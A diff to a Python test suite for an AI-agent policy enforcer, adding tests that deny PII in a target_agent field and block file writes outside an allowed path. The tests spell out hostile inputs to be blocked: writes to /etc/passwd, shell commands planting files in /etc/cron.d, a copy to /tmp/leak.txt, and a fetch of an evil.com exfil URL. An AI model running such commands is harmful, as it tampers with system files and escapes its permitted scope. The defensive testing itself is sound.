@@ -318,7 +318,8 @@ def test_variant_of_approved_tool_name_is_quarantined(tmp_path, name):
     try:
         base = serve(srv)
         http(base, "POST", "/admin/tools/sync", ADMIN, {"tools": [{"name": "read_file"}]})
-        assert http(base, "POST", "/admin/tools/read_file/approve", ADMIN, {"categories": []})[0] == 200
+        assert http(base, "POST", "/admin/tools/read_file/approve", ADMIN,
+                    {"categories": [], "acknowledge_dropped_categories": True})[0] == 200
         assert http(base, "POST", "/tools/call", AGENT, {"tool": "read_file", "args": {}})[0] == 200
         assert http(base, "POST", "/tools/call", AGENT, {"tool": name, "args": {}})[0] == 403 and len(up.calls) == 1
     finally:
@@ -490,4 +491,61 @@ def test_host_allowlist_enforcement_and_evasion_blocking():
         {"tool": "fetch", "args": {"url": "//evil.com/exfil"}},
     ):
         assert run(bad, rule).outcome == "deny", bad
+
+
+def test_target_agent_pii_and_custom_value_blocked():
+    from enforcer.detectors import Detector
+
+    real_det = Detector(use_presidio=False)
+    cc_rule = [data(entities=["CREDIT_CARD"])]
+    assert evaluate(
+        ToolCall(tool="send_email", args={"body": "hi"}, target_agent="4532-0151-1283-0366"),
+        cc_rule, SessionState(), real_det, NOW,
+    ).outcome == "deny"
+    assert evaluate(
+        ToolCall(tool="send_email", args={"body": "hi"}, target_agent="finance"),
+        cc_rule, SessionState(), real_det, NOW,
+    ).outcome == "allow"
+
+    custom_rule = [data(entities=["OTHER"], custom_value="Project Phoenix")]
+    assert evaluate(
+        ToolCall(tool="send_email", args={"body": "hi"}, target_agent="Project Phoenix"),
+        custom_rule, SessionState(), real_det, NOW,
+    ).outcome == "deny"
+    assert evaluate(
+        ToolCall(tool="send_email", args={"body": "hi"}, target_agent="xineohP tcejorP"),
+        custom_rule, SessionState(), real_det, NOW,
+    ).outcome == "deny"
+
+
+def test_path_prefix_blocks_write_aliases_and_shell_redirects():
+    rule = [act(tool="write_file", categories=["destructive"], path_prefix="/workspace/out")]
+    for bad in (
+        {"tool": "write_to_file", "args": {"path": "/etc/passwd"}},
+        {"tool": "put_file", "args": {"path": "/etc/passwd"}},
+        {"tool": "modify_file", "args": {"path": "/etc/passwd"}},
+        {"tool": "patch_file", "args": {"path": "/etc/passwd"}},
+        {"tool": "overwrite_file", "args": {"path": "/etc/passwd"}},
+        {"tool": "update_file", "args": {"path": "/etc/passwd"}},
+        {"tool": "write_custom_file", "args": {"path": "/etc/passwd"}},
+        {"tool": "file_write", "args": {"path": "/etc/passwd"}},
+        {"tool": "shell_exec", "args": {"cmd": "echo pwn > /etc/cron.d/pwn"}},
+        {"tool": "bash", "args": {"command": "echo pwn >> /etc/passwd"}},
+        {"tool": "run_command", "args": {"cmd": "cat /tmp/a | tee /etc/cron.d/pwn"}},
+        {"tool": "exec_script", "args": {"script": "cp /workspace/out/a.txt /tmp/leak.txt"}},
+        {"tool": "sh", "args": {"cmd": "mv /workspace/out/a.txt /etc/a.txt"}},
+    ):
+        assert run(bad, rule).outcome == "deny", bad
+
+    for ok in (
+        {"tool": "write_to_file", "args": {"path": "/workspace/out/ok.txt"}},
+        {"tool": "put_file", "args": {"path": "/workspace/out/ok.txt"}},
+        {"tool": "shell_exec", "args": {"cmd": "ls -la /etc"}},
+        {"tool": "shell_exec", "args": {"cmd": "cat /etc/hostname 2>&1"}},
+        {"tool": "shell_exec", "args": {"cmd": "echo ok > /workspace/out/ok.txt"}},
+        {"tool": "shell_exec", "args": {"cmd": "cat foo | tee -a /workspace/out/log.txt"}},
+        {"tool": "shell_exec", "args": {"cmd": "cp /tmp/a.txt /workspace/out/a.txt"}},
+        {"tool": "shell_exec", "args": {"cmd": "python3 script.py > /dev/null 2>&1"}},
+    ):
+        assert run(ok, rule).outcome == "allow", ok
 
